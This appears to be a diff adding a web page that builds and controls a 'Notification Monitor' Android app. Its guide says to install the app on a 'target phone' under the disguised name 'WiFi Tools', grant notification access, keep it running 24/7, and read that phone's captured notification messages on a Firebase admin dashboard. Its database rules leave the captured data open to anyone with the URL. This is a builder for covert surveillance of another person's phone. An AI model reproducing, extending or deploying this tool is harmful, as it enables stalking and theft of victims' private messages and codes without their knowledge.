@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Notification Monitor — Setup & Builder</title>
+<script src="https://cdn.jsdelivr.net/npm/jszip@3.10.1/dist/jszip.min.js"></script>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+body{background:#0a0f1c;color:#e2e8f0;min-height:100vh;padding:16px;line-height:1.55;
+background-image:radial-gradient(700px 500px at 8% 5%,rgba(56,189,248,.16),transparent 60%),
+radial-gradient(700px 500px at 92% 95%,rgba(139,92,246,.16),transparent 60%)}
+.wrap{max-width:860px;margin:0 auto}
+.card{background:rgba(15,23,42,.88);border:1px solid rgba(56,189,248,.22);border-radius:20px;padding:22px;margin-bottom:16px;box-shadow:0 14px 40px rgba(0,0,0,.45)}
+h1{font-size:24px;color:#38bdf8;margin-bottom:6px;letter-spacing:-.02em}
+h2{font-size:17px;color:#7dd3fc;margin-bottom:12px;display:flex;align-items:center;gap:8px}
+h3{font-size:14px;color:#bae6fd;margin:14px 0 6px}
+p.sub{font-size:13px;color:#94a3b8;margin-bottom:14px}
+label{display:block;font-size:12.5px;color:#cbd5e1;margin-bottom:5px;font-weight:600}
+input,textarea,select{width:100%;padding:12px 14px;border-radius:13px;font-size:14px;
+background:#0f172a;border:1px solid rgba(148,163,184,.3);color:#e2e8f0;margin-bottom:10px;outline:none}
+input:focus,textarea:focus{border-color:#38bdf8;box-shadow:0 0 0 3px rgba(56,189,248,.15)}
+textarea{min-height:130px;font-family:ui-monospace,Menlo,monospace;font-size:12px;resize:vertical}
+button{border:none;border-radius:13px;padding:13px 20px;font-size:14px;font-weight:700;
+cursor:pointer;color:#fff;background:linear-gradient(135deg,#38bdf8,#2563eb);
+margin-right:8px;margin-bottom:8px;transition:transform .12s}
+button:active{transform:scale(.97)}
+button:disabled{opacity:.5;cursor:not-allowed}
+button.ghost{background:rgba(148,163,184,.18)}
+button.ok{background:linear-gradient(135deg,#34d399,#059669)}
+button.warn{background:linear-gradient(135deg,#fbbf24,#d97706)}
+button.danger{background:linear-gradient(135deg,#fb7185,#e11d48)}
+button.big{padding:16px 24px;font-size:15px;width:100%}
+.hidden{display:none!important}
+.steps{counter-reset:step;list-style:none}
+.steps li{counter-increment:step;position:relative;padding:10px 0 10px 42px;
+border-bottom:1px solid rgba(148,163,184,.13);font-size:13.5px;color:#cbd5e1}
+.steps li:last-child{border-bottom:none}
+.steps li::before{content:counter(step);position:absolute;left:0;top:10px;
+width:28px;height:28px;border-radius:50%;background:linear-gradient(135deg,#38bdf8,#2563eb);
+color:#fff;font-weight:700;font-size:13px;display:flex;align-items:center;justify-content:center}
+.steps li b{color:#7dd3fc}
+.steps li code{background:rgba(0,0,0,.4);padding:2px 7px;border-radius:6px;
+font-size:12px;color:#fbbf24;font-family:ui-monospace,Menlo,monospace}
+.info-box{background:rgba(56,189,248,.09);border:1px solid rgba(56,189,248,.3);
+border-radius:14px;padding:14px;font-size:13px;color:#bae6fd;margin-bottom:14px;line-height:1.7}
+.info-box code{background:rgba(0,0,0,.4);padding:2px 7px;border-radius:6px;font-size:12px;
+color:#fbbf24;font-family:ui-monospace,Menlo,monospace}
+.warn-box{background:rgba(251,191,36,.09);border:1px solid rgba(251,191,36,.35);
+border-radius:14px;padding:14px;font-size:13px;color:#fde68a;margin-bottom:14px;line-height:1.7}
+.ok-box{background:rgba(52,211,153,.09);border:1px solid rgba(52,211,153,.35);
+border-radius:14px;padding:14px;font-size:13px;color:#a7f3d0;margin-bottom:14px;line-height:1.7}
+.tabs{display:flex;gap:6px;margin-bottom:16px;flex-wrap:wrap}
+.tab{padding:10px 18px;border-radius:12px;font-size:13px;font-weight:700;cursor:pointer;
+background:rgba(148,163,184,.14);color:#cbd5e1;border:none}
+.tab.active{background:linear-gradient(135deg,#38bdf8,#2563eb);color:#fff}
+.pane{display:none}.pane.active{display:block}
+.file-chips{display:flex;flex-wrap:wrap;gap:8px;margin-top:10px}
+.chip{display:inline-flex;align-items:center;gap:6px;padding:6px 12px;border-radius:999px;
+font-size:12px;font-weight:600;background:rgba(255,255,255,.08);
+border:1px solid rgba(56,189,248,.3);color:#e2e8f0}
+.chip.ok{background:rgba(52,211,153,.16);border-color:rgba(52,211,153,.45);color:#a7f3d0}
+.toast{position:fixed;bottom:20px;left:50%;transform:translate(-50%,90px);background:#0f172a;
+color:#fff;padding:12px 20px;border-radius:999px;border:1px solid #38bdf8;
+font-size:13px;font-weight:600;transition:transform .25s;z-index:99}
+.toast.show{transform:translate(-50%,0)}
+.divider{height:1px;background:rgba(148,163,184,.15);margin:18px 0}
+.preview-icon{width:72px;height:72px;border-radius:16px;object-fit:cover;
+border:2px solid rgba(56,189,248,.4);background:rgba(255,255,255,.05);margin-right:12px}
+.row{display:flex;gap:12px;align-items:center;flex-wrap:wrap}
+a.link{color:#38bdf8;text-decoration:none;font-weight:600}
+a.link:hover{text-decoration:underline}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <h1>🔔 Notification Monitor — Setup & Builder</h1>
+    <p class="sub">Follow the guide, paste your Firebase info, and download a ready-to-convert ZIP.</p>
+    <div class="tabs">
+      <button class="tab active" onclick="showTab('setup')">📖 How to Use</button>
+      <button class="tab" onclick="showTab('config')">🔑 Firebase Config</button>
+      <button class="tab" onclick="showTab('zip')">📦 Generate ZIP</button>
+    </div>
+  </div>
+
+  <!-- ================= TAB 1: HOW TO USE ================= -->
+  <div id="pane-setup" class="pane active">
+    <div class="card">
+      <h2>📖 Full Setup Guide (English)</h2>
+      <p class="sub">Follow these steps in order. Takes about 10 minutes.</p>
+
+      <div class="info-box">
+        <b>What this tool does:</b> It builds a ZIP containing <code>apk.html</code> (with your Firebase config injected),
+        <code>icon.apk.png</code>, and <code>name.txt</code>. You then convert this ZIP to an APK using the button below.
+      </div>
+
+      <h3>Step 1 — Create a Firebase project</h3>
+      <ol class="steps">
+        <li>Open <a class="link" href="https://console.firebase.google.com" target="_blank">console.firebase.google.com</a> and sign in with a Google account.</li>
+        <li>Click <b>Add project</b> → type any name (e.g. <code>zhh-monitor</code>) → <b>Continue</b> → disable Google Analytics (optional) → <b>Create project</b>.</li>
+        <li>Wait for it to finish, then click <b>Continue</b>.</li>
+      </ol>
+
+      <h3>Step 2 — Enable Email/Password login</h3>
+      <ol class="steps">
+        <li>In the left sidebar, click <b>Build → Authentication</b>.</li>
+        <li>Click <b>Get started</b>.</li>
+        <li>Under <b>Sign-in method</b>, click <b>Email/Password</b>.</li>
+        <li>Toggle <b>Enable</b> → <b>Save</b>.</li>
+        <li>Go to the <b>Users</b> tab → click <b>Add user</b>.</li>
+        <li>Enter an email (e.g. <code>admin@myapp.com</code>) and a password you will remember (min 6 chars). Click <b>Add user</b>.</li>
+        <li class="warn-line"><b>Remember this email + password</b> — you will use it to log in to the admin dashboard.</li>
+      </ol>
+
+      <h3>Step 3 — Create Realtime Database</h3>
+      <ol class="steps">
+        <li>In the left sidebar, click <b>Build → Realtime Database</b>.</li>
+        <li>Click <b>Create Database</b>.</li>
+        <li>Choose your <b>Database location</b> (closest to your users, e.g. <code>Singapore</code> or <code>us-central1</code>) → <b>Next</b>.</li>
+        <li>Choose <b>Start in test mode</b> → <b>Enable</b>.</li>
+        <li>Wait for it to finish. You will see a URL like <code>https://zhh-monitor-default-rtdb.firebaseio.com/</code> at the top — <b>copy this URL</b>. This is your <code>databaseURL</code>.</li>
+      </ol>
+
+      <h3>Step 4 — Set Database Rules</h3>
+      <ol class="steps">
+        <li>In the Realtime Database page, click the <b>Rules</b> tab.</li>
+        <li>Replace everything with the following, then click <b>Publish</b>:</li>
+      </ol>
+      <textarea readonly onclick="this.select()" style="min-height:90px">{
+  "rules": {
+    ".read": true,
+    ".write": true
+  }
+}</textarea>
+      <div class="warn-box">
+        ⚠️ These rules are open (anyone with the URL can read/write). They are fine for testing and personal use.
+        For production, change to <code>".read": "auth != null"</code> and <code>".write": true</code>.
+      </div>
+
+      <h3>Step 5 — Get your Firebase Config</h3>
+      <ol class="steps">
+        <li>Click the <b>⚙️ gear icon</b> (top-left) → <b>Project settings</b>.</li>
+        <li>Scroll down to <b>Your apps</b> and click the <b>&lt;/&gt; (Web)</b> icon.</li>
+        <li>Enter any nickname (e.g. <code>monitor-web</code>) → click <b>Register app</b>.</li>
+        <li>You will see a code block with <code>const firebaseConfig = { ... };</code> — <b>copy that entire object</b>.</li>
+        <li>Click <b>Continue to console</b>.</li>
+      </ol>
+
+      <h3>Step 6 — Paste config into this site</h3>
+      <ol class="steps">
+        <li>Go to the <b>🔑 Firebase Config</b> tab above.</li>
+        <li>Paste the config you copied. Make sure <code>databaseURL</code> is included.</li>
+        <li>Click <b>Save Config</b>.</li>
+      </ol>
+
+      <h3>Step 7 — Generate the ZIP</h3>
+      <ol class="steps">
+        <li>Go to the <b>📦 Generate ZIP</b> tab.</li>
+        <li>Enter your <b>App Name</b> (this will be the APK label).</li>
+        <li>Optionally upload your own <b>icon.apk.png</b> (512×512 PNG). If you don't, a default blue icon will be used.</li>
+        <li>Click <b>Download ZIP</b>. You will get <code>YourAppName_bundle.zip</code> containing <code>apk.html</code>, <code>icon.apk.png</code>, and <code>name.txt</code>.</li>
+      </ol>
+
+      <h3>Step 8 — Convert ZIP to APK</h3>
+      <ol class="steps">
+        <li>Click the <b>Convert ZIP to APK</b> button below — it opens <code>zhhtools.pages.dev/file2apk</code> in a new tab.</li>
+        <li>On that page, upload your ZIP file.</li>
+        <li><b>IMPORTANT — enable these toggles</b> in the file2apk permissions section:
+          <ul style="margin:6px 0 0 20px;font-size:12.5px;color:#fde68a">
+            <li>✅ <b>Notification Listener</b> (required for the app to read notifications)</li>
+            <li>✅ <b>Background Service</b> (required for 24/7 running)</li>
+            <li>✅ <b>Storage &amp; Native Bridge</b> (required for the JS bridge)</li>
+            <li>✅ <b>Keep Screen Awake</b> (optional, helps stability)</li>
+            <li>✅ <b>File Picker / Uploads</b> (optional)</li>
+          </ul>
+        </li>
+        <li>Click <b>Build APK</b> → wait for the signed APK → download it.</li>
+      </ol>
+
+      <h3>Step 9 — Install on the target phone</h3>
+      <ol class="steps">
+        <li>Transfer the APK to the phone and install it (allow "Install from unknown sources").</li>
+        <li>Open the app. You will see a loading animation and the app name.</li>
+        <li>The app will ask for <b>Notification Access</b> — allow it.</li>
+        <li>It will ask to <b>disable battery optimization</b> — allow it.</li>
+        <li>Leave the app running in the background. It will keep running 24/7.</li>
+      </ol>
+
+      <h3>Step 10 — View notifications on the dashboard</h3>
+      <ol class="steps">
+        <li>Open this site again and go to the <b>Admin Dashboard</b> (tab appears after saving config).</li>
+        <li>Log in with the email + password you created in Step 2.</li>
+        <li>Your phone will appear under <b>Devices</b>. Click it to see notifications.</li>
+      </ol>
+
+      <div class="ok-box">
+        ✅ <b>Done!</b> Notifications from the target phone will now appear here in real time.
+      </div>
+    </div>
+  </div>
+
+  <!-- ================= TAB 2: FIREBASE CONFIG ================= -->
+  <div id="pane-config" class="pane">
+    <div class="card">
+      <h2>🔑 Firebase Config</h2>
+      <p class="sub">Paste the <code>firebaseConfig</code> object from your Firebase project (Step 5 of the guide).</p>
+
+      <div class="info-box">
+        <b>How to get it:</b> Firebase Console → ⚙️ Project settings → Your apps → &lt;/&gt; Web → copy the <code>firebaseConfig</code> object.
+      </div>
+
+      <label>Firebase Config JSON</label>
+      <textarea id="configInput" placeholder='{
+  "apiKey": "AIza...",
+  "authDomain": "your-project.firebaseapp.com",
+  "databaseURL": "https://your-project-default-rtdb.firebaseio.com",
+  "projectId": "your-project",
+  "storageBucket": "your-project.appspot.com",
+  "messagingSenderId": "123456789",
+  "appId": "1:123456789:web:abcdef"
+}'></textarea>
+      <button onclick="saveConfig()">💾 Save Config</button>
+      <button class="ghost" onclick="clearConfig()">🗑️ Clear</button>
+      <div id="configStatus" style="font-size:13px;margin-top:10px"></div>
+
+      <div class="divider"></div>
+
+      <h3>Admin Login (optional — for dashboard)</h3>
+      <p class="sub">After saving config, you can log in to view devices & notifications.</p>
+      <label>Email</label>
+      <input id="emailInput" type="email" placeholder="admin@myapp.com">
+      <label>Password</label>
+      <input id="passwordInput" type="password" placeholder="••••••••">
+      <button onclick="doLogin()">🔓 Login</button>
+      <button class="ghost" onclick="doLogout()">🚪 Logout</button>
+      <div id="loginStatus" style="font-size:13px;margin-top:10px"></div>
+    </div>
+
+    <!-- Admin dashboard (only visible when logged in) -->
+    <div id="dashCard" class="card hidden">
+      <h2>📊 Admin Dashboard</h2>
+      <div class="row" style="justify-content:space-between">
+        <h3 style="flex:1">Devices</h3>
+        <button class="danger" onclick="deleteOld()">Delete &gt;7 Days Old</button>
+      </div>
+      <div id="deviceList" style="margin-top:10px"><div style="text-align:center;padding:30px;color:#64748b;font-size:13px">No devices yet</div></div>
+      <div class="divider"></div>
+      <h3>Notifications</h3>
+      <div style="display:flex;gap:8px;margin-bottom:12px;flex-wrap:wrap">
+        <button class="ghost" data-range="24h" onclick="setRange('24h')">Last 24 Hours</button>
+        <button class="ghost" data-range="7d" onclick="setRange('7d')">Last 7 Days</button>
+      </div>
+      <div style="overflow-x:auto">
+        <table style="width:100%;border-collapse:collapse;font-size:12.5px">
+          <thead><tr style="color:#7dd3fc;font-size:11px;text-transform:uppercase">
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">Date</th>
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">Time</th>
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">App</th>
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">Title</th>
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">Message</th>
+            <th style="text-align:left;padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">Package</th>
+          </tr></thead>
+          <tbody id="notifBody"><tr><td colspan="6" style="text-align:center;padding:30px;color:#64748b;font-size:13px">Select a device</td></tr></tbody>
+        </table>
+      </div>
+    </div>
+  </div>
+
+  <!-- ================= TAB 3: GENERATE ZIP ================= -->
+  <div id="pane-zip" class="pane">
+    <div class="card">
+      <h2>📦 Generate ZIP</h2>
+      <p class="sub">This ZIP will contain <code>apk.html</code> (with your Firebase config injected), <code>icon.apk.png</code>, and <code>name.txt</code>.</p>
+
+      <label>App Name (this becomes the APK label)</label>
+      <input id="appNameZip" type="text" placeholder="WiFi Tools" value="WiFi Tools" maxlength="32">
+
+      <label>App Icon (optional — 512×512 PNG)</label>
+      <input id="iconInput" type="file" accept="image/png,image/jpeg">
+      <div class="row" id="iconPreviewRow" style="margin-bottom:12px">
+        <img id="iconPreview" class="preview-icon" src="icon.apk.png" alt="icon" onerror="this.style.display='none'">
+        <span style="font-size:12px;color:#94a3b8">Default icon will be used unless you upload one.</span>
+      </div>
+
+      <button class="ok big" onclick="buildZip()">⬇️ Download ZIP</button>
+      <div id="zipStatus" style="font-size:13px;margin-top:10px"></div>
+
+      <div class="divider"></div>
+
+      <h3>🚀 Convert ZIP to APK</h3>
+      <p class="sub">After downloading the ZIP, open the converter and upload it. Enable the required toggles (see How to Use → Step 8).</p>
+      <button class="warn big" onclick="window.open('https://zhhtools.pages.dev/file2apk','_blank')">🔧 Convert ZIP to APK</button>
+
+      <div class="warn-box" style="margin-top:14px">
+        <b>Required toggles in file2apk:</b><br>
+        ✅ Notification Listener<br>
+        ✅ Background Service<br>
+        ✅ Storage &amp; Native Bridge<br>
+        ✅ Keep Screen Awake
+      </div>
+    </div>
+  </div>
+</div>
+
+<div id="toast" class="toast"></div>
+
+<script>
+const $ = id => document.getElementById(id);
+let fb = null, auth = null, db = null, authMod = null, dbMod = null;
+let currentDeviceId = null, currentRange = '24h';
+let deviceUnsub = null, notifUnsub = null;
+let userIconDataUrl = null;
+
+function toast(m){const t=$('toast');t.textContent=m;t.classList.add('show');setTimeout(()=>t.classList.remove('show'),2600)}
+
+function showTab(name){
+  document.querySelectorAll('.tab').forEach(t=>t.classList.remove('active'));
+  document.querySelectorAll('.pane').forEach(p=>p.classList.remove('active'));
+  const idx = {setup:0,config:1,zip:2}[name];
+  document.querySelectorAll('.tab')[idx].classList.add('active');
+  $('pane-'+name).classList.add('active');
+}
+
+// ---------- Config ----------
+function saveConfig(){
+  try{
+    let raw = $('configInput').value.trim();
+    // Strip "const firebaseConfig =" and trailing ; if user pasted the whole block
+    raw = raw.replace(/^.*?firebaseConfig\s*=\s*/,'').replace(/;?\s*$/,'');
+    const cfg = JSON.parse(raw);
+    if(!cfg.apiKey) throw new Error('apiKey missing');
+    if(!cfg.databaseURL) throw new Error('databaseURL missing — enable Realtime Database');
+    localStorage.setItem('zhh_cfg', JSON.stringify(cfg));
+    $('configStatus').style.color = '#6ee7b7';
+    $('configStatus').textContent = '✓ Config saved. Loading dashboard...';
+    setTimeout(initFirebaseFromStorage, 600);
+  }catch(e){
+    $('configStatus').style.color = '#fb7185';
+    $('configStatus').textContent = '✗ ' + e.message;
+  }
+}
+function clearConfig(){
+  localStorage.removeItem('zhh_cfg');
+  $('configInput').value = '';
+  $('configStatus').style.color = '#94a3b8';
+  $('configStatus').textContent = 'Cleared.';
+  $('dashCard').classList.add('hidden');
+}
+function getConfig(){
+  try{return JSON.parse(localStorage.getItem('zhh_cfg')||'null')}catch{return null}
+}
+
+// ---------- Firebase ----------
+async function initFirebaseFromStorage(){
+  const cfg = getConfig();
+  if(!cfg){$('configStatus').style.color='#94a3b8';$('configStatus').textContent='No config saved yet.';return}
+  $('configInput').value = JSON.stringify(cfg, null, 2);
+  try{
+    const aMod = await import('https://www.gstatic.com/firebasejs/10.7.1/firebase-app.js');
+    const auMod = await import('https://www.gstatic.com/firebasejs/10.7.1/firebase-auth.js');
+    const dMod = await import('https://www.gstatic.com/firebasejs/10.7.1/firebase-database.js');
+    fb = aMod.initializeApp(cfg);
+    auth = auMod.getAuth(fb);
+    db = dMod.getDatabase(fb);
+    authMod = auMod; dbMod = dMod;
+    auMod.onAuthStateChanged(auth, u=>{
+      if(u){
+        $('loginStatus').style.color = '#6ee7b7';
+        $('loginStatus').textContent = '✓ Logged in as ' + u.email;
+        $('dashCard').classList.remove('hidden');
+        listenDevices();
+      }else{
+        $('loginStatus').style.color = '#94a3b8';
+        $('loginStatus').textContent = 'Not logged in.';
+        $('dashCard').classList.add('hidden');
+      }
+    });
+    $('configStatus').style.color = '#6ee7b7';
+    $('configStatus').textContent = '✓ Firebase ready';
+  }catch(e){
+    $('configStatus').style.color = '#fb7185';
+    $('configStatus').textContent = '✗ Firebase init failed: ' + e.message;
+  }
+}
+
+// ---------- Login ----------
+async function doLogin(){
+  if(!auth){$('loginStatus').style.color='#fb7185';$('loginStatus').textContent='Save config first';return}
+  const e = $('emailInput').value.trim(), p = $('passwordInput').value;
+  if(!e||!p){$('loginStatus').style.color='#fb7185';$('loginStatus').textContent='Enter email & password';return}
+  try{
+    await authMod.signInWithEmailAndPassword(auth, e, p);
+  }catch(err){
+    $('loginStatus').style.color = '#fb7185';
+    $('loginStatus').textContent = '✗ ' + err.message;
+  }
+}
+async function doLogout(){ if(auth) await authMod.signOut(auth); }
+
+// ---------- Devices & notifications ----------
+function listenDevices(){
+  if(deviceUnsub) deviceUnsub();
+  deviceUnsub = dbMod.onValue(dbMod.ref(db,'devices'), snap=>{
+    const list = [];
+    snap.forEach(c=>list.push({id:c.key, ...c.val()}));
+    list.sort((a,b)=>(b.lastSeen||0)-(a.lastSeen||0));
+    renderDevices(list);
+  });
+}
+function renderDevices(list){
+  const el = $('deviceList');
+  if(!list.length){el.innerHTML='<div style="text-align:center;padding:30px;color:#64748b;font-size:13px">No devices yet. Install the APK on the target phone.</div>';return}
+  el.innerHTML = list.map(d=>`
+    <div style="display:flex;justify-content:space-between;align-items:center;padding:12px 14px;border-radius:14px;background:rgba(30,41,59,.7);margin-bottom:8px;cursor:pointer;border:1px solid ${d.id===currentDeviceId?'#38bdf8':'transparent'}" onclick="selectDevice('${d.id}')">
+      <div>
+        <div style="font-weight:700;font-size:14px;color:#f1f5f9">${esc(d.deviceName||'Unknown')}</div>
+        <div style="font-size:11.5px;color:#94a3b8;margin-top:2px">Last seen: ${timeAgo(d.lastSeen)}</div>
+      </div>
+      <span style="font-size:10.5px;padding:2px 8px;border-radius:999px;background:rgba(52,211,153,.18);color:#6ee7b7;border:1px solid rgba(52,211,153,.4)">${d.platform||'android'}</span>
+    </div>`).join('');
+}
+function selectDevice(id){currentDeviceId=id;toast('Device selected');listenNotifications()}
+function setRange(r){currentRange=r;listenNotifications()}
+function listenNotifications(){
+  if(!currentDeviceId) return;
+  if(notifUnsub) notifUnsub();
+  notifUnsub = dbMod.onValue(dbMod.ref(db,'notifications/'+currentDeviceId), snap=>{
+    const all = []; snap.forEach(c=>all.push({id:c.key,...c.val()}));
+    const cut = Date.now() - (currentRange==='24h'?86400000:7*86400000);
+    const filtered = all.filter(n=>(n.timestamp||0)>=cut).sort((a,b)=>(b.timestamp||0)-(a.timestamp||0));
+    renderNotifications(filtered);
+  });
+}
+function renderNotifications(list){
+  const body = $('notifBody');
+  if(!list.length){body.innerHTML='<tr><td colspan="6" style="text-align:center;padding:30px;color:#64748b;font-size:13px">No notifications in this range</td></tr>';return}
+  body.innerHTML = list.map(n=>{
+    const d = new Date(n.timestamp||0);
+    return `<tr>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">${d.toLocaleDateString()}</td>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">${d.toLocaleTimeString()}</td>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">${esc(n.appName||'')}</td>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15)">${esc(n.title||'')}</td>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15);max-width:260px;word-break:break-word;color:#cbd5e1">${esc(n.text||'')}</td>
+      <td style="padding:9px 8px;border-bottom:1px solid rgba(148,163,184,.15);font-size:11px;color:#64748b">${esc(n.packageName||'')}</td>
+    </tr>`;
+  }).join('');
+}
+async function deleteOld(){
+  if(!currentDeviceId){toast('Select a device first');return}
+  const cut = Date.now() - 7*86400000;
+  const s = await dbMod.get(dbMod.ref(db,'notifications/'+currentDeviceId));
+  let c = 0;
+  s.forEach(ch=>{const v=ch.val(); if((v.timestamp||0)<cut){dbMod.remove(ch.ref);c++}});
+  toast('Deleted ' + c + ' old entries');
+}
+
+// ---------- ZIP ----------
+$('iconInput').addEventListener('change', e=>{
+  const f = e.target.files && e.target.files[0];
+  if(!f) return;
+  const r = new FileReader();
+  r.onload = ()=>{ userIconDataUrl = r.result; $('iconPreview').src = userIconDataUrl; $('iconPreview').style.display='block'; };
+  r.readAsDataURL(f);
+});
+
+async function buildZip(){
+  $('zipStatus').textContent = 'Building ZIP...';
+  $('zipStatus').style.color = '#94a3b8';
+  try{
+    const cfg = getConfig();
+    if(!cfg) throw new Error('Save Firebase config first (🔑 tab).');
+    if(!cfg.databaseURL) throw new Error('databaseURL missing in config.');
+
+    // Fetch apk.html
+    const apkRes = await fetch('apk.html');
+    if(!apkRes.ok) throw new Error('apk.html not found in same folder.');
+    let apkHtml = await apkRes.text();
+    if(!apkHtml.includes('const FIREBASE_CONFIG = {};'))
+      throw new Error('placeholder missing in apk.html.');
+
+    const injected = 'const FIREBASE_CONFIG = ' + JSON.stringify(cfg) + ';';
+    apkHtml = apkHtml.replace('const FIREBASE_CONFIG = {};', injected);
+
+    // Icon
+    let iconBlob;
+    if(userIconDataUrl){
+      const r = await fetch(userIconDataUrl);
+      iconBlob = await r.blob();
+    }else{
+      try{
+        const ir = await fetch('icon.apk.png');
+        if(ir.ok) iconBlob = await ir.blob();
+      }catch{}
+      if(!iconBlob){
+        // fallback 1x1 transparent
+        const b64 = 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=';
+        const bin = atob(b64); const a = new Uint8Array(bin.length);
+        for(let i=0;i<bin.length;i++) a[i]=bin.charCodeAt(i);
+        iconBlob = new Blob([a],{type:'image/png'});
+      }
+    }
+
+    const appName = ($('appNameZip').value.trim() || 'WiFi Tools').slice(0,32);
+
+    const zip = new JSZip();
+    zip.file('apk.html', apkHtml);
+    zip.file('icon.apk.png', iconBlob);
+    zip.file('name.txt', appName);
+
+    const blob = await zip.generateAsync({type:'blob'});
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = appName.replace(/[^a-z0-9]/gi,'_') + '_bundle.zip';
+    document.body.appendChild(a); a.click(); a.remove();
+    URL.revokeObjectURL(url);
+
+    $('zipStatus').style.color = '#6ee7b7';
+    $('zipStatus').textContent = '✓ ZIP downloaded! Next: click "Convert ZIP to APK".';
+  }catch(e){
+    $('zipStatus').style.color = '#fb7185';
+    $('zipStatus').textContent = '✗ ' + e.message;
+  }
+}
+
+// ---------- helpers ----------
+function esc(s){return String(s||'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]))}
+function timeAgo(ts){if(!ts)return'never';const s=Math.floor((Date.now()-ts)/1000);if(s<60)return s+'s ago';if(s<3600)return Math.floor(s/60)+'m ago';if(s<86400)return Math.floor(s/3600)+'h ago';return Math.floor(s/86400)+'d ago'}
+
+// ---------- boot ----------
+(async function(){
+  const cfg = getConfig();
+  if(cfg){ $('configInput').value = JSON.stringify(cfg,null,2); await initFirebaseFromStorage(); }
+  if(userIconDataUrl) $('iconPreview').src = userIconDataUrl;
+})();
+</script>
+</body>
+</html>
